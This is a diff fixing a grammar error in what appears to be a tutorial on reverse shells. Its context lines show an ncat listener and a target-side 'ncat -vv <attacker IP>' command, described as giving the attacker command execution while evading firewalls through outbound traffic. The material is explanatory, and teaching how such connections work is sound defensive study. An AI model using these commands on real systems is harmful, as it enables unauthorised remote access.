@@ -33,4 +33,4 @@ ncat -l 8080 -vv
 ncat -vv <attacker IP>
 ```
 
-The attacker is now logged into the target system and can execute commands. This example works evades most firewalls because it takes advantage of outbound traffic. 
+The attacker is now logged into the target system and can execute commands. This example evades most firewalls because it takes advantage of outbound traffic. 
